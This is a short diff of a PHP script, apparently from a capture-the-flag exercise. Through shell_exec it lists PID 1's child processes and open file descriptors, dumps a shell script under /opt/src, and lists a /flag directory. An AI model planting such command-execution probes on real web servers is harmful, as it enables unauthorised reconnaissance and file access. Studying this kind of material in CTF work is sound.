@@ -1,10 +1,13 @@
 <?php
-echo "=== ESTADO DEL SCRIPT ===\n";
-echo shell_exec("ps -p 1 -o pid,stat,wchan:32,args");
+echo "=== LALALA.SH ===\n";
+echo file_get_contents('/opt/src/lalala.sh');
 
-echo "\n=== CONTENIDO ACTUAL ===\n";
-echo htmlspecialchars(file_get_contents('/opt/src/execme.sh'));
+echo "\n=== PROCESOS HIJOS DE PID 1 ===\n";
+echo shell_exec("ps --ppid 1 -o pid,user,stat,args");
 
-echo "\n=== PROCESO CAT ===\n";
-echo shell_exec("ps -eo pid,ppid,user,stat,args | grep '[c]at -'");
+echo "\n=== DESCRIPTORES DE PID 1 ===\n";
+echo shell_exec("ls -l /proc/1/fd 2>&1");
+
+echo "\n=== DIRECTORIO FLAG ===\n";
+echo shell_exec("ls -la /flag/");
 ?>
